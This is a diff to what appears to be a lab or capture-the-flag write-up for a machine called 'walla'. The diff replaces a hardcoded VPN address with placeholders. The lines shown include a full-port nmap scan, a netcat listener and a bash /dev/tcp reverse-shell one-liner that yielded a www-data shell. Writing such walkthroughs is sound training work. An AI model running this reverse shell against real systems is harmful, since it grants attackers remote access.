@@ -28,7 +28,7 @@ The first scan came back almost empty — nothing useful on the common ports. Th
 
 ```bash
 export TARGET=<walla-ip>
-export LHOST=192.168.45.152   # my tun0 / VPN address
+export LHOST=<attacker-ip>    # my tun0 / VPN address
 
 # First pass found nothing I could use, so scan every port
 nmap -p- -sT -T4 -v --open $TARGET
@@ -67,7 +67,7 @@ nc -lvnp 42042
 I ran this in the web console tab:
 
 ```bash
-bash -c 'bash -i >& /dev/tcp/192.168.45.152/42042 0>&1'
+bash -c 'bash -i >& /dev/tcp/$LHOST/42042 0>&1'
 ```
 
 A shell came back as **`www-data`**.
